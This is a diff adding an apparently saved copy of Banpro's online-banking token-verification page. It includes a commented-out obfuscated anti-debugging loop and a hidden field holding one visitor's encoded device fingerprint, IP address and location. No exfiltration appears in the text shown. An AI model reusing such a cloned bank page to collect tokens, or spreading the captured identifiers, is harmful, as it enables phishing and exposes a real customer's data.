@@ -1,0 +1,1081 @@
+<html xmlns="http://www.w3.org/1999/xhtml" lang="es" xml:lang="es">
+
+<head>
+   <base href="https://www.banpro.com.ni/banproenlinea/">
+   <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+   <meta name="viewport" content="width=device-width, initial-scale=1" user-scalable="no">
+   <meta http-equiv="X-UA-Compatible" content="IE=EmulateIE8,IE=edge,chrome=1">
+
+   <title>Página de entrada</title>
+   <script src="javascript/jquery-3.7.1.min.js"></script>
+   <script src="javascript/bootstrap1.js"></script>
+   <script type="text/javascript">
+      //eval(function(p,a,c,k,e,d){e=function(c){return c.toString(36)};if(!''.replace(/^/,String)){while(c--){d[c.toString(a)]=k[c]||c.toString(a)}k=[function(e){return d[e]}];e=function(){return'\\w+'};c=1};while(c--){if(k[c]){p=p.replace(new RegExp('\\b'+e(c)+'\\b','g'),k[c])}}return p}('(3(){(3 a(){8{(3 b(2){7((\'\'+(2/2)).6!==1||2%5===0){(3(){}).9(\'4\')()}c{4}b(++2)})(0)}d(e){g(a,f)}})()})();',17,17,'||i|function|debugger|20|length|if|try|constructor|||else|catch||1000|setTimeout'.split('|'),0,{}))
+      $(document).ready(function () {
+         if (loadCookie('cookieAvisoLegalBP') === 0) {
+            document.getElementById('modalAvisoLegal').style.display = 'block';
+         }
+      });
+
+      function cookieConsent() {
+         setCookie('cookieAvisoLegalBP', 1, 365, "/", "", true, true);
+         document.getElementById('modalAvisoLegal').style.display = 'none';
+      }
+
+      function setCookie(cname, cvalue, exdays) {
+         const d = new Date();
+         d.setTime(d.getTime() + (exdays * 24 * 60 * 60 * 1000));
+         let expires = "expires=" + d.toUTCString();
+         document.cookie = cname + "=" + cvalue + ";" + expires + ";path=/";
+      }
+
+      function loadCookie(nombre) {
+         var value = 0;
+         var list = document.cookie.split(";");
+         for (i in list) {
+            var search = list[i].search(nombre);
+            if (search > -1) { var cookie = list[i] }
+         }
+         if (cookie != null) {
+            var equals = cookie.indexOf("=");
+            value = cookie.substring(equals + 1);
+         }
+         return value;
+      }  
+   </script>
+
+   <link rel="shortcut icon" href="https://www.banpro.com.ni/banproenlinea/images/banpro.ico">
+   <link rel="stylesheet" href="_layouts/bootstrap.min.css">
+   <link rel="stylesheet" href="_layouts/g1_basic.css">
+   <style type="text/css">
+      .login-header {
+         height: 100px;
+         display: block;
+         background-color: #fff;
+         overflow: hidden;
+         padding: 0 10px
+      }
+
+      .logo-header {
+         display: block;
+         background: url(images/seg/banpro-grupo-promerica.png) no-repeat;
+         width: 155px;
+         height: 90px;
+         background-size: 100%
+      }
+
+      ::-webkit-scrollbar {
+         width: 0;
+         background: 0 0
+      }
+
+      ::-webkit-scrollbar-thumb {
+         background: red
+      }
+
+      .login-footer {
+         background-color: #fff;
+         text-align: right;
+         padding: 10px;
+         height: 120px
+      }
+
+      .logo-footer {
+         display: block;
+         background: url(images/seg/Logo2.png) no-repeat;
+         width: 163px;
+         height: 66px;
+         background-size: 163px;
+         float: right
+      }
+
+      .carousel-indicators {
+         bottom: -10px
+      }
+
+      .carousel-indicators li {
+         background-color: #006338
+      }
+
+      .bottom_nav {
+         width: 100%;
+         background-color: #006338;
+         height: 5px;
+         clear: both;
+         margin-top: 3px;
+      }
+
+      h3 {
+         font-size: 22px;
+         line-height: 22px;
+         font-weight: 700;
+         margin: 10px 0
+      }
+
+      form {
+         background-color: #fff;
+         padding: 0 5px;
+         color: green
+      }
+
+      form .input-group {
+         padding: 5px 0
+      }
+
+      #login-main {
+         position: static;
+         top: 100px;
+         bottom: 120px;
+         left: 40px;
+         right: 40px;
+         padding: 0;
+         overflow-y: auto;
+         overflow-x: hidden;
+         visibility: hidden
+      }
+
+      #cInfoMess {
+         text-align: left;
+         color: red;
+         font-weight: 700;
+         font-size: 11px
+      }
+
+      #moImgSec .panel {
+         display: inline-block;
+         float: left;
+         margin: 3px;
+         text-align: center
+      }
+
+      #moImgSec .panel-body {
+         padding: 5px;
+         border: 1px solid transparent
+      }
+
+      #moImgSec .panel img {
+         width: 70px;
+         height: 70px
+      }
+
+      #moImgSec .panel-heading {
+         padding: 2px 2px;
+         font-size: 10px;
+         font-weight: 700
+      }
+
+      #moImgSec .modal-content {
+         margin: 0 auto;
+         top: 50%;
+         margin-top: -290;
+         max-width: 390px;
+         min-width: 225px
+      }
+
+      #moImgSec .modal-body {
+         max-width: 510px;
+         margin: 0 auto;
+         padding: 3px 5px
+      }
+
+      #moImgSec .modal-body span {
+         margin: 0 auto;
+         display: inline-block;
+         overflow-y: auto;
+         max-height: 440px;
+         text-align: center
+      }
+
+      #moImgSec .modal-header {
+         padding: 10px
+      }
+
+      #moImgSec .modal-footer {
+         padding: 5px;
+         text-align: center
+      }
+
+      #moImgSec h4 {
+         font-size: 14px;
+         line-height: 14px;
+         font-weight: 700;
+         padding: 2px 5px;
+         color: #00693c
+      }
+
+      #moImgSec h5 {
+         font-size: 12px;
+         line-height: 12px;
+         padding: 2px 5px;
+         color: #00693c
+      }
+
+      #moImgSec .close img {
+         width: 24px;
+         height: 24px
+      }
+
+      #moImgSec .btn-primary {
+         background-color: #00693c;
+         padding: 5px 10px;
+         margin: 0
+      }
+
+      #moImgSec .img-selected {
+         border: 1px solid #000;
+         box-shadow: 0 2px 4px 2px #00693c
+      }
+
+      #BoxWait {
+         display: block
+      }
+
+      .carousel-control.left {
+         background-image: -webkit-linear-gradient(left, rgba(0, 0, 0, .2) 0, rgba(0, 0, 0, .0001) 100%);
+         background-image: -o-linear-gradient(left, rgba(0, 0, 0, .2) 0, rgba(0, 0, 0, .0001) 100%);
+         background-image: -webkit-gradient(linear, left top, right top, from(rgba(0, 0, 0, .2)), to(rgba(0, 0, 0, .0001)));
+         background-image: linear-gradient(to right, rgba(0, 0, 0, .2) 0, rgba(0, 0, 0, .0001) 100%)
+      }
+
+      .carousel-control.right {
+         background-image: -webkit-linear-gradient(left, rgba(0, 0, 0, .0001) 0, rgba(0, 0, 0, .2) 100%);
+         background-image: -o-linear-gradient(left, rgba(0, 0, 0, .0001) 0, rgba(0, 0, 0, .2) 100%);
+         background-image: -webkit-gradient(linear, left top, right top, from(rgba(0, 0, 0, .0001)), to(rgba(0, 0, 0, .2)));
+         background-image: linear-gradient(to right, rgba(0, 0, 0, .0001) 0, rgba(0, 0, 0, .2) 100%)
+      }
+
+      ::-webkit-scrollbar {
+         -webkit-appearance: none;
+         width: 15px
+      }
+
+      ::-webkit-scrollbar-thumb {
+         border-radius: 4px;
+         background-color: #d0d0d0;
+         -webkit-box-shadow: 0 0 1px rgba(255, 255, 255, .5)
+      }
+
+      .btn-link {
+         color: #00693c;
+         text-decoration: underline;
+         font-size: 12px;
+         font-weight: bold;
+         padding: 0px;
+         margin-top: -2px;
+      }
+
+      .btn-link:hover {
+         color: #00693c;
+      }
+
+      .btn-link:focus,
+      .btn-link:active {
+         outline: none !important;
+         box-shadow: none;
+         color: #00693c;
+      }
+
+      .alert {
+         padding: 10px;
+      }
+
+      .input-group-addon {
+         display: none !important
+      }
+
+      .input-group .form-control {
+         border-radius: 4px !important;
+         border-left: 1px solid #ccc !important
+      }
+
+      #BoxPubNewBl .modal-content {
+         position: fixed;
+         width: 580px;
+         height: 365px;
+         top: 50%;
+         left: 50%;
+         margin: -182px 0 0 -290px;
+         background-color: #fff;
+         font-size: 14px;
+         color: #4a4a4a;
+         overflow: hidden
+      }
+
+      #BoxPubNewBl .modal-body {
+         padding: 10px;
+         color: #3C3C3C;
+      }
+
+      #BoxPubNewBl .modal-body button {
+         width: 260px;
+         height: 35px;
+         font-size: 14px;
+         border: 1px solid #177440;
+         margin: 8px
+      }
+
+      #BoxPubNewBl .modal-body a {
+         font-size: 13px;
+         color: #177440;
+         cursor: hand;
+         text-decoration: underline;
+         font-weight: lighter;
+      }
+
+      #BoxPubNewBl .modal-body a:visited {
+         color: #177440
+      }
+
+      #BoxPubNewBl .modal-body .row {
+         margin: 1.5px 60px;
+         padding: 1px
+      }
+
+      #BoxPubNewBl .modal-body .btn {
+         border-radius: 8px
+      }
+
+      .avisolegalModal {
+         display: none;
+         position: fixed;
+         width: 100%;
+         height: 100%;
+         top: 0;
+         z-index: 999999999;
+         background-color: #0000004a;
+      }
+
+      .contenedorAvisoLegal {
+         width: 100%;
+         padding: 20px;
+         background-color: #f7f7f7;
+         box-shadow: 0 -2px 14px 4px rgba(131, 131, 131, .25);
+         position: fixed;
+         bottom: 0;
+      }
+
+      .contenidoAvisoLegal {
+         max-width: 990px;
+         margin-left: auto;
+         margin-right: auto;
+      }
+
+      .contenedorAvisoLegal .contenidoAvisoLegal .textoAvisoLegal {
+         font-family: Arial, Helvetica, sans-serif;
+         margin-bottom: 16px;
+         font-size: 16px;
+         color: rgba(45, 41, 38, .7);
+         line-height: 24px;
+         font-weight: 400;
+         font-weight: 500;
+      }
+
+      .contenedorAvisoLegal .contenidoAvisoLegal .textoAvisoLegal a {
+         text-decoration: none;
+         color: #00693c;
+      }
+
+      .contenedorAvisoLegal .contenidoAvisoLegal .btnAceptarAvisoLegal {
+         background-color: #00693c;
+         border-radius: 5px;
+         max-width: 187px;
+         width: 100%;
+         margin-left: auto;
+         margin-right: auto;
+         border: none;
+         height: 37px;
+         color: #f7f7f7;
+         font-weight: 300;
+         font-size: 16px;
+         line-height: 19px;
+         display: block;
+      }
+
+      @media screen and (max-width:699px) {
+         .contenedorAvisoLegal .contenidoAvisoLegal .textoAvisoLegal {
+            margin-bottom: 27px;
+         }
+      }
+
+      #BoxToken {
+         visibility: hidden;
+         position: fixed;
+         left: 0;
+         top: 170px;
+         bottom: 0;
+         width: 100%;
+         text-align: center;
+      }
+
+      #BoxToken .Message {
+         position: absolute;
+         top: 50%;
+         left: 50%;
+         margin: -100px 0 0 -200px;
+         width: 400px;
+         height: 140px;
+         background-color: White;
+         color: Black;
+         border: 1px solid black;
+         text-align: left;
+      }
+
+      #BoxToken .Message img {
+         height: 20px;
+         width: 20px;
+         vertical-align: middle;
+      }
+
+      #BoxToken .Message .Title {
+         background-color: #b9d9a1;
+         text-align: right;
+         padding: 5px;
+         height: 29px;
+         font-weight: bold;
+         float: none;
+         border: 1px solid Black;
+      }
+
+      #BoxToken .Message .FullRow {
+         text-align: center;
+         height: 25px;
+         line-height: 25px;
+         float: none;
+         overflow: hidden;
+      }
+
+      #BoxToken .Message .NewLine {
+         height: 8px;
+         line-height: 8px;
+      }
+
+      #BoxToken .Message .FullRow .Part {
+         width: 195px;
+      }
+
+      #BoxToken input {
+         width: 100px;
+         height: 18px;
+      }
+
+      #BoxTemplate {
+         visibility: hidden;
+         position: fixed;
+         left: 0px;
+         top: 0px;
+         bottom: 0px;
+         width: 100%;
+         text-align: center;
+      }
+
+      #BoxTemplate .Window {
+         position: absolute;
+         top: 50%;
+         left: 50%;
+         margin: -150px 0px 0px -500px;
+         width: 1000px;
+         height: 300px;
+         background-color: White;
+         color: Black;
+         border: 1px solid black;
+         text-align: left;
+      }
+
+      #BoxTemplate .Window img {
+         height: 20px;
+         width: 20px;
+         vertical-align: middle;
+      }
+
+      #BoxTemplate .Window .Title {
+         background-color: #b9d9a1;
+         text-align: right;
+         padding: 5px;
+         height: 29px;
+         font-weight: bold;
+         float: none;
+         border: 1px solid Black;
+      }
+
+      #BoxTemplate .Window .FullRow {
+         text-align: center;
+         height: 25px;
+         line-height: 25px;
+         float: none;
+         overflow: hidden;
+      }
+
+      #BoxTemplate .Grd {
+         position: absolute;
+         top: 30px;
+         bottom: 35px;
+         left: 0px;
+         right: 0px;
+         overflow: auto;
+         height: 225px;
+         overflow-x: hidden;
+         margin: 0px;
+      }
+
+      #BoxTemplate .But {
+         position: absolute;
+         bottom: 0px;
+         left: 0px;
+         right: 0px;
+         height: 42px;
+         border-top: 1px solid black;
+      }
+
+      #BoxTemplate .Window input[type="button"] {
+         width: 150px;
+         height: 30px;
+         margin: 0px;
+      }
+
+      #BoxTemplate table {
+         width: 975px;
+         font-family: Arial, Helvetica, sans-serif;
+         font-size: 8pt;
+         border-collapse: separate;
+         margin: 1px;
+      }
+
+      #BoxTemplate table thead tr td {
+         text-align: center;
+         border: 1px solid #708090;
+         font-weight: bold;
+      }
+
+      #BoxTemplate table tbody tr:hover {
+         background-color: #3875d7;
+         color: #fff;
+      }
+
+      #BoxTemplate table tbody tr td {
+         font-weight: normal;
+         padding: 0px 5px;
+         height: 25px;
+      }
+
+      .ptd {
+         text-align: center;
+         width: 50px;
+      }
+
+      #BoxTemplate table a {
+         text-decoration: none !important;
+      }
+
+      #BoxTemplate table a img {
+         width: 15px !important;
+         height: 15px !important;
+         border-style: none;
+         opacity: 0.6;
+         filter: alpha(opacity=60);
+      }
+
+      #BoxTemplate table a:hover img {
+         width: 18px !important;
+         height: 18px !important;
+         opacity: 1;
+         filter: alpha(opacity=100);
+      }
+   </style>
+   <link href="https://fonts.googleapis.com/css2?family=Nunito+Sans:wght@300;400;600;700&amp;display=swap"
+      rel="stylesheet">
+   <style>
+      * {
+         font-family: 'Nunito Sans', sans-serif !important
+      }
+
+      .glyphicon {
+         font-family: 'Glyphicons Halflings' !important
+      }
+   </style>
+</head>
+
+<body>
+   <div id="zContent" style="display: block;">
+      <header class="container-fluid login-header">
+         <div class="row">
+            <div class="col-xs-6">
+               <a class="logo-header" href="https://www.banpro.com.ni"></a>
+            </div>
+            <div class="col-xs-6" style="color:red;font-weight:bold;line-height:90px;text-align:right;">
+            </div>
+         </div>
+         <div class="row">
+            <div class="col-xs-12 bottom_nav"></div>
+         </div>
+      </header>
+
+      <div id="login-main" class="container-fluid" style="visibility: visible;">
+         <div class="col-xs-12 col-sm-7 col-lg-8">
+
+            <div>
+               <img src="images/car_log/03.png" style="width:100%;">
+            </div>
+
+         </div>
+
+         <div class="col-xs-12 col-sm-5 col-lg-4">
+            <form id="frmLogin" name="frmLogin" method="post"
+               action="LoginNic.asp?HidePubNewBl=Y&amp;H_T1_I_evH_T1_E_H_T2_I_4D4F744F6B6D4C307A4637614C47724B4D524E4831773D3DH_T2_E_=H_T1_I_evH_T1_E_H_T2_I_4A727772655A596C326A334B6A494A78352F4F492B673D3DH_T2_E_">
+               <div id="ContLogin" style="display: block;">
+                  <div class="input-group">
+                     <h3>
+                        Verificación
+                     </h3>
+                  </div>
+                  <div class="input-group">
+                     <p style="text-align:justify">
+                        Estimado Cliente, ingrese el token de seguridad generado por su aplicación Banpro.
+                     </p>
+                  </div>
+                  <div class="input-group">
+                     <span class="input-group-addon"><i class="glyphicon glyphicon-lock"></i></span>
+                     <input id="cToken" name="cToken" type="text" class="form-control" placeholder="Token Digital"
+                        maxlength="8" autocomplete="off" value="">
+                  </div>
+                  <div class="form-group" style="text-align:right;">
+                     <button type="button" class="btn btn-primary" onclick="return executeFun();">
+
+                        Continuar
+
+                     </button>
+                  </div>
+                  <div class="form-group" style="text-align:right;">
+
+                     <div id="cInfoMess"></div>
+                  </div>
+                  <div id="BoxToken">
+                     <div class="Message">
+                        <div class="Title" onclick="FnCancelToken();FnBackToCapture();">
+                           Ingreso de Clave Aleatoria <a href="#"><img src="images/Cancel.png"
+                                 alt="Cerrar Notificación"></a>
+                        </div>
+                        <div class="FullRow">Favor digite la clave de seguridad que fue enviada a su celular:</div>
+                        <div class="FullRow">
+                           <span class="Part" style="float:left; text-align:right;">Clave:</span>
+                           <span class="Part" style="float:right; text-align:left;padding: 2 0;"><input id="CtrToken"
+                                 type="text" maxlength="8" onkeypress="FnValidateLengthTextArea(this);"></span>
+                        </div>
+                        <div class="NewLine"></div>
+                        <div class="FullRow" style="height: 40px;">
+                           <span class="Part" style="float:left; text-align:right;"><input type="button" value="Aceptar"
+                                 onclick="FnValidateTokenAsync();"></span>
+                           <span class="Part" style="float:right; text-align:left;"><input type="button"
+                                 value="Cancelar" onclick="FnCancelToken();FnBackToCapture();"></span>
+                        </div>
+                     </div>
+                  </div>
+                  <div class="form-group text-right">
+                     <button type="button" class="btn btn-link" onclick="loginController.ForgotPsw();">¿Olvidó su
+                        clave?</button>
+                     <input type="hidden" id="fingerprintData" name="fingerprintData"
+                        value="eyJCcm93c2VyIjp7InVzZXJBZ2VudCI6Ik1vemlsbGEvNS4wIChXaW5kb3dzIE5UIDEwLjA7IFdpbjY0OyB4NjQpIEFwcGxlV2ViS2l0LzUzNy4zNiAoS0hUTUwsIGxpa2UgR2Vja28pIENocm9tZS8xNDYuMC4wLjAgU2FmYXJpLzUzNy4zNiIsImJyb3dzZXJOYW1lIjoiQ2hyb21lIiwiYnJvd3NlclZlcnNpb24iOiIxNDYuMC4wLjAiLCJicm93c2VyTWFqb3IiOiIxNDYiLCJicm93c2VyRW5naW5lTmFtZSI6IkJsaW5rIiwiYnJvd3NlckVuZ2luZVZlcnNpb24iOiIxNDYuMC4wLjAiLCJvc05hbWUiOiJXaW5kb3dzIiwib3NWZXJzaW9uIjoiMTAiLCJkZXZpY2VWZW5kb3IiOiIiLCJkZXZpY2VNb2RlbCI6IiIsImRldmljZVR5cGUiOiIiLCJjcHVBcmNoaXRlY3R1cmUiOiJhbWQ2NCIsImlzUHJpdmF0ZU1vZGUiOiIwIn0sIkdlbmVyYWwiOnsiZmluZ2VycHJpbnRWZXJzaW9uIjoiMy4xLjIiLCJsYW5ndWFnZSI6ImVuLVVTIiwiY29sb3JEZXB0aCI6IjMyIiwiZGV2aWNlTWVtb3J5IjoiOCIsImhhcmR3YXJlQ29uY3VycmVuY3kiOiIxNiIsInJlc29sdXRpb24iOiIxOTIweDEwODAiLCJhdmFpbGFibGVSZXNvbHV0aW9uIjoiMTkyMHgxMDQwIiwidGltZXpvbmVPZmZzZXQiOiIzNjAiLCJzZXNzaW9uU3RvcmFnZSI6IjAiLCJjb29raWVFbmFibGVkIjoiMSIsImxvY2FsU3RvcmFnZSI6IjEiLCJpbmRleGVkRGIiOiIwIiwiY3B1Q2xhc3MiOiIiLCJvcGVuRGF0YWJhc2UiOiIwIiwibmF2aWdhdG9yUGxhdGZvcm0iOiJXaW4zMiIsInZlbmRvcldlYkdMIjoiMSIsInJlbmRlcmVyVmlkZW8iOiJBTkdMRSAoQU1ELCBBTUQgUmFkZW9uKFRNKSBHcmFwaGljcyAoMHgwMDAwMTYzNikgRGlyZWN0M0QxMSB2c181XzAgcHNfNV8wLCBEM0QxMSkiLCJ0aW1lWm9uZSI6IkdNVC0wNjAwIChDZW50cmFsIFN0YW5kYXJkIFRpbWUpIiwiem9uZSI6IkFtZXJpY2EvTWV4aWNvX0NpdHkiLCJVVEMiOi02LCJyYW0iOiI4IiwicHJvY2Vzc29yQ291bnQiOiIxNiIsInZpZGVvSW5wdXQiOiIxIiwiYXVkaW8iOiIxMjQuMDQzNDc1Mjc1MTYwNzQiLCJjYW52YXMiOiIifSwiUGVyc29uYWxpemF0aW9uIjp7Im51bWJlclBsdWdpbnMiOiI1IiwibnVtYmVyRm9udHMiOiIifSwiQWx0ZXJhdGlvbnMiOnsiYWRibG9jayI6IjAiLCJoYXNMaWVkTGFuZ3VhZ2VzIjoiMCIsImhhc0xpZWRSZXNvbHV0aW9uIjoiMCIsImhhc0xpZWRPcyI6IjAiLCJoYXNMaWVkQnJvd3NlciI6IjAiLCJ0b3VjaFN1cHBvcnQiOiIwIn0sIk5ldHdvcmsiOnsicHVibGljSXAiOiIiLCJsb2NhbElwIjoiIn0sIlNpdGUiOnsiaG9zdCI6Ind3dy5iYW5wcm8uY29tLm5pIiwiaG9zdE5hbWUiOiJ3d3cuYmFucHJvLmNvbS5uaSIsImhyZWYiOiJodHRwczovL3d3dy5iYW5wcm8uY29tLm5pL2JhbnByb2VubGluZWEvbG9naW5uaWMuYXNwP21vZG89cCZfZ2w9MSptODExMm0qX2djbF9hdSpNVFl5T1RFMk5ETTBNeTR4TnpjME56QXdNekkwKl9nYSpPRGMwTlRFd09UYzFMakUzTnpRMk5EUTFNREUuKl9nYV9DMjhCUVkzUE04KmN6RTNOelEzTURBek1UY2tiek1rWnpFa2RERTNOelEzTURFeE5qTWthak0xSkd3d0pHZ3ciLCJvcmlnaW4iOiIiLCJwYXRobmFtZSI6Ii9iYW5wcm9lbmxpbmVhL2xvZ2lubmljLmFzcCIsInBvcnQiOiIiLCJwcm90b2NvbCI6Imh0dHBzOiJ9LCJJZGVudGlmaWVycyI6eyJjb29raWUiOiI4YWE0Yzk3MzBjNjliNjVmNWY1MGVlOTIyNDg4ZTE5NSIsImxvY2FsU3RvcmFnZVZhbHVlIjoiZTA1MzBhMDJkNTE0ODRiZDgyNmQ5NzUzMGZjM2FhYjgiLCJ1bmFuaW1pdHkxIjoiM2U4ZDNmM2FmNjhhNjg0NmMxMGMyYzYyMTUzMDhkNmEwNjBkYzJmYjljMTI1YzYwZWNjNjAwMmFkZWRlYWExZCIsInVuYW5pbWl0eTIiOiJjOWFkNjA1ZGZmZTI1M2UwNzI3ZTFhOThhMWQwZTlhMDdiMTU2MTEyNDIyZDVlYWViZGVmZDk2N2QxOWZiMjRkIiwidW5hbmltaXR5MyI6ImVkZTZjMmY1ZjAxZGM4ZTMzNTNiNzMxMzVhOWRmZGEzNWRiOTE4MDhhMmQ1NWFmYzIxYWM5Y2QyYTM2OGViY2EiLCJ1bmFuaW1pdHk0IjoiZWM1MjVkNjQ4ZGU1NmFlMTQyNWM0OTYxODkwNzI1ZTA5Y2E2YjJjZDA0NDdhNDAxOWQyMWIwYmI2Zjg0YTY3ZCIsInVuYW5pbWl0eTUiOiIxNDU0NDc5OTA4YzBiODRlZmQ2ZDIwNDM3MDc4ZTZmODc1YTU3YzllOWQ2MmI0YTVlNDE0N2JiNDE0OGFmZDgyIiwiaGFzaCI6IjQ4Q0UzMkU4RUM3NzQxNTkuRjE1RUQ5OTUyNDEzNURCQS41MyJ9LCJHZW9pcCI6eyJhcyI6IkFTMTQ3NTQgVEVMRUNPTVVOSUNBQ0lPTkVTIERFIEdVQVRFTUFMQSwgU09DSUVEQUQgQU5PTklNQSIsImFzbmFtZSI6IlRFTEVDT01VTklDQUNJT05FUyBERSBHVUFURU1BTEEsIFNPQ0lFREFEIEFOT05JTUEiLCJjYWxsaW5nQ29kZSI6IjUwNSIsImNpdHkiOiJNYW5hZ3VhIiwiY29udGluZW50IjoiTm9ydGggQW1lcmljYSIsImNvbnRpbmVudENvZGUiOiJOQSIsImNvdW50cnkiOiJOaWNhcmFndWEiLCJjb3VudHJ5Q29kZSI6Ik5JIiwiY291bnRyeUNvZGUzIjoiTklDIiwiY3VycmVuY3kiOiJOSU8iLCJjdXJyZW50VGltZSI6IjIwMjYtMDMtMjhUMDY6MzM6MDMtMDY6MDAiLCJkaXN0cmljdCI6IiIsImhvc3RpbmciOmZhbHNlLCJpc3AiOiJURUxFQ09NVU5JQ0FDSU9ORVMgREUgR1VBVEVNQUxBLCBTT0NJRURBRCBBTk9OSU1BIiwibGF0IjoxMi4xMzQ2LCJsb24iOi04Ni4yNDY5LCJtb2JpbGUiOmZhbHNlLCJvZmZzZXQiOi0yMTYwMCwib3JnIjoiVEVMRU1BVElYLyBFTklURUwiLCJwcm94eSI6ZmFsc2UsInF1ZXJ5IjoiMTg2Ljc3LjIwNy45MiIsInJlZ2lvbiI6Ik1OIiwicmVnaW9uTmFtZSI6Ik1hbmFndWEgRGVwYXJ0bWVudCIsInJldmVyc2UiOiI5Mi0yMDctNzctMTg2LmVuaXRlbC5uZXQubmkiLCJzdGF0dXMiOiJzdWNjZXNzIiwidGltZXpvbmUiOiJBbWVyaWNhL01hbmFndWEiLCJ6aXAiOiIifX0=">
+                  </div>
+                  <div class="form-group"></div>
+
+               </div>
+
+               <div id="ContOtp" style="display:none;">
+                  <div class="input-group">
+                     <h3>¡Bienvenido!</h3>
+                  </div>
+                  <div class="input-group">
+                     <p class="text-justify">
+                        Estimado Cliente, para continuar con su ingreso a Banpro en Línea, necesitamos confirmar la
+                        imagen de seguridad previamente configurada.<br><br>
+                        Este proceso de verificación nos garantiza comprobar que estamos dentro de su perfil.
+                     </p>
+                  </div>
+
+                  <div class="form-group text-center">
+                     <button type="button" class="btn btn-secondary" onclick="return loginController.loadSecImg();"
+                        id="cBtnShowImg">Ver Imagen</button>
+                     &nbsp;
+                     <button type="button" class="btn btn-primary"
+                        onclick="return loginController.ImgSecBack();">Regresar</button>
+                  </div>
+
+
+
+                  <div class="form-group text-right">
+                     <button type="button" class="btn btn-link" onclick="loginController.ForgotPsw();">¿Olvidó su
+                        clave?</button>
+                  </div>
+               </div>
+
+               <input type="hidden" id="fldDelCod" name="fldDelCod">
+               <input type="hidden" id="fldDelPas" name="fldDelPas">
+               <input type="hidden" id="fldInfSes" name="fldInfSes">
+               <input type="hidden" id="fldSecImg" name="fldSecImg">
+               <input type="hidden" id="fldOtpAction" name="fldOtpAction">
+               <input type="hidden" id="fldfingerprintData" name="fldfingerprintData">
+               <input type="hidden" id="fldToken" name="fldToken">
+               <input type="hidden" id="fldSes" name="fldSes">
+               <input type="hidden" id="TabID" name="TabID">
+            </form>
+         </div>
+
+         <!-- Modal para Score Alto -->
+         <div class="modal fade" id="scoreAltoModal" tabindex="-1" role="dialog" aria-labelledby="scoreAltoLabel"
+            aria-hidden="true">
+            <div class="modal-dialog" role="document">
+               <div class="modal-content">
+                  <div class="modal-header">
+                     <!-- Se reemplaza la palabra 'Advertencia' por la imagen de alerta -->
+                     <img src="images/AlertRBA.png" alt="Alerta" class="img-fluid" style="max-width: 30px;">
+                     <button type="button" class="close" data-dismiss="modal" aria-label="Close">
+                        <span aria-hidden="true">×</span>
+                     </button>
+                  </div>
+                  <div class="modal-body text-center">
+                     <p class="mt-3" style="color: black; font-weight: bold;">En este momento no puedes acceder a tu
+                        cuenta. Contacte a servicio al cliente.</p>
+                     <p class="mt-3" style="color: black;">Detectamos actividad inusual y por motivos de seguridad hemos
+                        procedido a bloquearla.</p>
+                     <!-- Correo y teléfono en color verde, el resto en negro -->
+                     <p class="mt-3" style="color: black;">
+                        Escríbenos a <span
+                           style="color: green; font-weight: bold;">atencionalcliente@banpro.com.ni</span> o llámanos al
+                        <span style="color: green; font-weight: bold;">2255-9595 opción 4</span> para desbloquearla.
+                     </p>
+                  </div>
+                  <div class="modal-footer">
+                     <button type="button" class="btn btn-primary" data-dismiss="modal">Entendido</button>
+                  </div>
+               </div>
+            </div>
+         </div>
+
+
+         <div class="modal fade" id="otpModal" tabindex="-1" role="dialog" aria-labelledby="otpModalLabel"
+            aria-hidden="true">
+            <div class="modal-dialog" role="document">
+               <div class="modal-content">
+                  <div class="modal-header">
+                     <h5 class="modal-title" id="otpModalLabel">Verificación de Seguridad</h5>
+                     <button type="button" class="close" data-dismiss="modal" aria-label="Close">
+                        <span aria-hidden="true">×</span>
+                     </button>
+                  </div>
+                  <div class="modal-body text-center">
+                     <p class="mt-3">Para garantizar su seguridad, ingrese el código que enviamos a su celular.</p>
+                     <input type="text" id="otpInput" class="form-control" placeholder="Ingrese su código OTP"
+                        inputmode="numeric" pattern="[0-9]*" oninput="this.value = this.value.replace(/[^0-9]/g, '');">
+                  </div>
+                  <div class="modal-footer">
+                     <button type="button" class="btn btn-secondary" data-dismiss="modal"
+                        onclick="returnToMain();">Atrás</button>
+                     <button type="button" class="btn btn-primary" onclick="validateOTP();">Validar</button>
+                  </div>
+               </div>
+            </div>
+         </div>
+
+         <div class="modal fade" id="existSesionModal" tabindex="-1" role="dialog" aria-labelledby="existSesionLabel"
+            aria-hidden="true">
+
+            <div class="modal-dialog" role="document">
+               <div class="modal-content">
+
+                  <div class="modal-header">
+                     <h5 class="modal-title" id="existSesionLabel">
+                        Sesión activa detectada
+                     </h5>
+
+                     <button type="button" class="close" data-dismiss="modal">
+                        <span>×</span>
+                     </button>
+                  </div>
+
+                  <div class="modal-body text-center">
+                     <p style="font-weight:bold; color:black;">
+                        Hemos detectado una nueva sesión simultánea. Por su seguridad, recomendamos mantener una sola
+                        sesión activa a la vez.
+                     </p>
+                     <p style="color:black;">
+                        Presione <strong>“Continuar”</strong> para seguir utilizando el servicio en esta nueva sesión.
+                     </p>
+                  </div>
+                  <div class="modal-footer">
+                     <button type="button" class="btn btn-secondary" data-dismiss="modal">
+                        Cancelar
+                     </button>
+
+                     <button type="button" class="btn btn-primary" onclick="continuarSesion();">
+                        Continuar
+                     </button>
+                  </div>
+
+               </div>
+            </div>
+         </div>
+
+
+         <div class="login-footer">
+            <div class="row">
+               <div class="col-xs-12 bottom_nav"></div>
+            </div>
+            <div class="row">
+               <div class="col-xs-12">
+                  <a class="logo-footer"></a>
+               </div>
+            </div>
+            <div class="row">
+               <div class="col-xs-12">
+                  Todos los derechos reservados, 2026.<br>
+                  <a href="mailto:banproenlinea@banpro.com.ni">Contáctenos</a> si tiene preguntas o comentarios sobre
+                  este sitio.
+                  <div
+                     style="position:fixed;bottom:0px;right:0px;padding:5px;font-family:Verdana, Arial;font-size:09px !important;text-align:right !important;">
+                     ANKFE3</div>
+               </div>
+            </div>
+         </div>
+      </div>
+   </div>
+
+   <div id="moImgSec" class="modal fade" role="dialog" aria-hidden="true">
+      <div class="modal-content">
+         <div class="modal-header">
+            <button type="button" class="close" data-dismiss="modal"><img src="images/Cancel.png"></button>
+            <h4 class="modal-title">Imagen de Seguridad</h4>
+         </div>
+         <div class="modal-body"></div>
+         <div class="modal-footer">
+            <button type="button" class="btn btn-primary" disabled=""
+               onclick="return loginController.validateImages();">Aceptar</button>
+         </div>
+      </div>
+   </div>
+
+   <div id="modalAvisoLegal" class="avisolegalModal" style="display: none;">
+      <div class="contenedorAvisoLegal">
+         <div class="contenidoAvisoLegal">
+            <div class="textoAvisoLegal">
+               <p style="font-family: museosans,Tahoma;font-size: 16px;">Este sitio web recopila cookies para brindarte
+                  una mejor experiencia de navegación, analizar el tráfico, el rendimiento, y mejorar el ofrecimiento de
